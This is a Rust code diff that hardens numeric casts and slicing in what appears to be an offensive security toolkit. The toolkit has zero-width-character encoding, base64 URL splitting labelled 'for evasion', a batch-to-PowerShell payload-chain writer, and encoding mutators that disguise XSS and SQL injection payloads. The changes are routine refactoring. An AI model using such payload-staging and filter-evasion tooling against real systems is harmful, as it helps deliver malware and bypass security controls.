@@ -160,26 +160,28 @@ const ZERO_WIDTH_CHARS: [char; 8] = [
 ];
 
 pub fn encode_zero_width(data: &[u8]) -> String {
-    let total_bits = data.len() as u64 * 8;
-    let estimated_chars = total_bits.div_ceil(3) as usize;
+    let total_bits = u64::try_from(data.len())
+        .unwrap_or(u64::MAX)
+        .saturating_mul(8);
+    let estimated_chars = usize::try_from(total_bits.div_ceil(3)).unwrap_or(usize::MAX);
     let mut result = String::with_capacity(estimated_chars);
 
     let mut buffer: u32 = 0;
     let mut bits_in_buffer = 0;
 
     for &byte in data {
-        buffer = (buffer << 8) | (byte as u32);
+        buffer = (buffer << 8) | u32::from(byte);
         bits_in_buffer += 8;
         while bits_in_buffer >= 3 {
             bits_in_buffer -= 3;
-            let bit_value = ((buffer >> bits_in_buffer) & 0x07) as usize;
+            let bit_value = usize::try_from((buffer >> bits_in_buffer) & 0x07).unwrap_or(0);
             result.push(ZERO_WIDTH_CHARS[bit_value]);
         }
     }
 
     if bits_in_buffer > 0 {
         let padded_bits = (buffer << (3 - bits_in_buffer)) & 0x07;
-        result.push(ZERO_WIDTH_CHARS[padded_bits as usize]);
+        result.push(ZERO_WIDTH_CHARS[usize::try_from(padded_bits).unwrap_or(0)]);
     }
 
     result
@@ -212,7 +214,7 @@ pub fn decode_zero_width(text: &str) -> Vec<u8> {
         bits_in_buffer += 3;
         if bits_in_buffer >= 8 {
             bits_in_buffer -= 8;
-            let byte = ((buffer >> bits_in_buffer) & 0xff) as u8;
+            let byte = u8::try_from((buffer >> bits_in_buffer) & 0xff).unwrap_or(0);
             result.push(byte);
         }
     }
@@ -231,7 +233,7 @@ pub fn visualize_zero_width(text: &str) -> String {
             '\u{2060}' => result.push_str("[101]"),
             '\u{FEFF}' => result.push_str("[110]"),
             '\u{034F}' => result.push_str("[111]"),
-            _ => result.push_str(&format!("[{:04X}]", ch as u32)),
+            _ => result.push_str(&format!("[{:04X}]", u32::from(ch))),
         }
     }
     result
@@ -252,12 +254,22 @@ fn char_boundary_mid(s: &str) -> usize {
     mid
 }
 
+/// Split `s` at `mid` without `split_at`: both slices exist by construction
+/// when `mid` comes from [`char_boundary_mid`]; on any inconsistency the
+/// whole string lands in the second half instead of panicking.
+fn split_at_boundary(s: &str, mid: usize) -> (&str, &str) {
+    match (s.get(..mid), s.get(mid..)) {
+        (Some(a), Some(b)) => (a, b),
+        _ => ("", s),
+    }
+}
+
 /// Split a URL into two base64-encoded halves for evasion
 pub fn base64_split_encode(url: &str) -> Result<(String, String)> {
     if url.is_empty() {
         anyhow::bail!("URL must not be empty");
     }
-    let (first, second) = url.split_at(char_boundary_mid(url));
+    let (first, second) = split_at_boundary(url, char_boundary_mid(url));
     Ok((
         BASE64_STANDARD.encode(first),
         BASE64_STANDARD.encode(second),
@@ -290,9 +302,17 @@ pub fn write_bat_payload_chain(stage1_path: &str, url: &str, output_ps1: &str) -
     let mut rng = rng();
     symbols.shuffle(&mut rng);
 
-    let s2 = symbols[0].to_string();
-    let s3 = symbols[1].to_string();
-    let s4 = symbols[2].to_string();
+    // Shuffled above; pop the three picks (the vec holds 22 entries, so the
+    // empty fallback is unreachable in practice).
+    let pop_symbol = |v: &mut Vec<&str>| -> String {
+        match v.pop() {
+            Some(s) => s.to_string(),
+            None => String::new(),
+        }
+    };
+    let s2 = pop_symbol(&mut symbols);
+    let s3 = pop_symbol(&mut symbols);
+    let s4 = pop_symbol(&mut symbols);
 
     let (part1_b64, part2_b64) = base64_split_encode(url)?;
 
@@ -1216,10 +1236,10 @@ fn mutator_encode_double_url(payload: &str) -> Vec<String> {
             double.push(c);
         } else {
             for b in c.to_string().as_bytes() {
-                let pair = crate::native::hex::byte_to_upper(*b);
+                let [hi, lo] = crate::native::hex::byte_to_upper(*b);
                 double.push_str("%25");
-                double.push(pair[0] as char);
-                double.push(pair[1] as char);
+                double.push(char::from(hi));
+                double.push(char::from(lo));
             }
         }
     }
@@ -1233,7 +1253,7 @@ fn mutator_encode_unicode_escape(payload: &str) -> Vec<String> {
             if c.is_ascii_alphanumeric() || c == ' ' {
                 c.to_string()
             } else {
-                format!("\\u{:04X}", c as u32)
+                format!("\\u{:04X}", u32::from(c))
             }
         })
         .collect::<String>();
@@ -1244,7 +1264,7 @@ fn mutator_encode_unicode_escape(payload: &str) -> Vec<String> {
             if c.is_ascii_alphanumeric() {
                 c.to_string()
             } else {
-                format!("%u{:04X}", c as u32)
+                format!("%u{:04X}", u32::from(c))
             }
         })
         .collect::<String>();
@@ -1261,7 +1281,7 @@ fn mutator_encode_html_entities(payload: &str) -> Vec<String> {
             '"' => "&quot;".to_string(),
             '\'' => "&#39;".to_string(),
             '&' => "&amp;".to_string(),
-            _ if !c.is_ascii_alphanumeric() && c != ' ' => format!("&#{};", c as u32),
+            _ if !c.is_ascii_alphanumeric() && c != ' ' => format!("&#{};", u32::from(c)),
             _ => c.to_string(),
         })
         .collect::<String>();
@@ -1272,7 +1292,7 @@ fn mutator_encode_html_entities(payload: &str) -> Vec<String> {
             if c.is_ascii_alphanumeric() || c == ' ' {
                 c.to_string()
             } else {
-                format!("&#x{:X};", c as u32)
+                format!("&#x{:X};", u32::from(c))
             }
         })
         .collect::<String>();
@@ -1415,9 +1435,15 @@ fn sql_comment_inject(payload: &str) -> Vec<String> {
         for i in 1..chars.len() {
             if chars[i - 1].is_alphabetic() && chars[i].is_alphabetic() {
                 let mut new = String::new();
-                new.extend(&chars[..i]);
+                match chars.get(..i) {
+                    Some(prefix) => new.extend(prefix),
+                    None => {}
+                }
                 new.push_str("/**/");
-                new.extend(&chars[i..]);
+                match chars.get(i..) {
+                    Some(rest) => new.extend(rest),
+                    None => {}
+                }
                 results.push(new);
             }
         }
@@ -1431,7 +1457,8 @@ fn sql_comment_inject(payload: &str) -> Vec<String> {
     for kw in &keywords {
         if upper.contains(kw) && kw.len() >= 2 {
             let mid = kw.len() / 2;
-            let split_kw = format!("{}/**/{}", &kw[..mid], &kw[mid..]);
+            let (kw_a, kw_b) = split_at_boundary(kw, mid);
+            let split_kw = format!("{}/**/{}", kw_a, kw_b);
             results.push(replace_case_insensitive(payload, kw, &split_kw));
         }
     }
@@ -1504,13 +1531,10 @@ fn sql_concat_split(payload: &str) -> Vec<String> {
         // char-boundary split: a raw `len()/2` byte index would panic on a
         // multi-byte-UTF-8 payload.
         let mid = char_boundary_mid(payload);
-        results.push(format!(
-            "CONCAT('{}','{}')",
-            &payload[..mid],
-            &payload[mid..]
-        ));
-        results.push(format!("'{}'+'{}'", &payload[..mid], &payload[mid..]));
-        results.push(format!("'{}'||'{}'", &payload[..mid], &payload[mid..]));
+        let (head, tail) = split_at_boundary(payload, mid);
+        results.push(format!("CONCAT('{}','{}')", head, tail));
+        results.push(format!("'{}'+'{}'", head, tail));
+        results.push(format!("'{}'||'{}'", head, tail));
         if payload.len() <= 20 {
             let chr_str: String = payload
                 .bytes()
@@ -1610,7 +1634,7 @@ fn nosql_unicode_escape(payload: &str) -> Vec<String> {
         .chars()
         .map(|c| {
             if c == '$' || c == '.' || c == '{' || c == '}' {
-                format!("\\u{:04X}", c as u32)
+                format!("\\u{:04X}", u32::from(c))
             } else {
                 c.to_string()
             }
@@ -1972,7 +1996,9 @@ mod tests {
     fn zero_width_round_trips_every_residue() {
         // Hits every (8N mod 3) padding case: 0,1,2 bits trailing.
         for n in 0..=24 {
-            let payload: Vec<u8> = (0..n).map(|i| (i as u8).wrapping_mul(31)).collect();
+            let payload: Vec<u8> = (0..n)
+                .map(|i| u8::try_from(i).unwrap_or(0).wrapping_mul(31))
+                .collect();
             round_trip(&payload);
         }
     }
@@ -2001,12 +2027,14 @@ mod tests {
         // LinkFlags at header offset 20.
         let flags = u32::from_le_bytes(bytes[20..24].try_into().expect("flags slice")); // audit-allow: test
         assert_eq!(flags, 0x0000_0189); // audit-allow: test
-        assert_eq!(flags & 0x0000_0004, 0, "HasLinkInfo must be clear: none emitted"); // audit-allow: test
-        assert_eq!(flags & 0x0000_0020, 0, "HasWorkingDir must be clear: none emitted"); // audit-allow: test
+        // HasLinkInfo / HasWorkingDir must be clear: none emitted.
+        assert_eq!(flags & 0x0000_0004, 0); // audit-allow: test
+        assert_eq!(flags & 0x0000_0020, 0); // audit-allow: test
         assert_ne!(flags & LINK_FLAG_IS_UNICODE, 0); // audit-allow: test
         // Walk the layout a parser would: 76-byte header, empty IDList,
         // then Name and IconLocation counted strings, ending exactly at EOF.
-        assert_eq!(u16::from_le_bytes(bytes[76..78].try_into().expect("idlist")), 2); // audit-allow: test
+        let idlist = u16::from_le_bytes(bytes[76..78].try_into().expect("idlist")); // audit-allow: test
+        assert_eq!(idlist, 2); // audit-allow: test
         let mut pos = 78usize;
         let mut strings = Vec::new();
         for _ in 0..2 {
@@ -2016,7 +2044,10 @@ mod tests {
             pos += 2;
             let units: Vec<u16> = bytes[pos..pos + count * 2]
                 .chunks_exact(2)
-                .map(|c| u16::from_le_bytes([c[0], c[1]]))
+                .map(|c| match c {
+                    [lo, hi] => u16::from_le_bytes([*lo, *hi]),
+                    _ => 0,
+                })
                 .collect();
             pos += count * 2;
             strings.push(String::from_utf16_lossy(&units));
